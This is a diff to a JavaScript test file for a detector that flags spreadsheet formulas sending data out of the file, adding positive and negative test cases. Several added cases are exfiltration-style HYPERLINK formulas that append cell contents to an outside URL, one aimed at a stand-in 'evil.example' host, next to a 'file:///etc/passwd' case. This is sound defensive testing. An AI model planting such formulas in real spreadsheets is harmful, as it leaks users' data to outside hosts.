@@ -21,6 +21,10 @@ describe('a formula that leaves the file', () => {
     'HYPERLINK("file:///etc/passwd")',
     'HYPERLINK("https://a.example/?q="&A1)&HYPERLINK(A1)',
     'HYPERLINK(A1)',
+    'HYPERLINK("https://a.example"&"@evil.example/")',
+    'HYPERLINK("https://a.example/?q="&A1,"Total")',
+    'HYPERLINK("https://a.example/" & A1)',
+    'HYPERLINK("https://a.example/"^A1,"Total")',
     'IF(TRUE,HYPERLINK)',
   ])('is found: %s', (formula) => {
     expect(leavesTheFile(formula)).not.toBeNull();
@@ -35,6 +39,8 @@ describe('a formula that leaves the file', () => {
     '"WEBSERVICE(1)|[Book]Sheet!A1"',
     'HYPERLINK("https://a.example/report","Report")',
     'HYPERLINK("#Two!A1","Two")',
+    'HYPERLINK( "https://a.example/report" , "To "&A1 )',
+    'HYPERLINK("https://a.example/report")&A1',
     'IMAGES+CALLS',
     'IFERROR(VLOOKUP(A2,Rates!A:B,2,FALSE),0)',
   ])('is not found in %s', (formula) => {
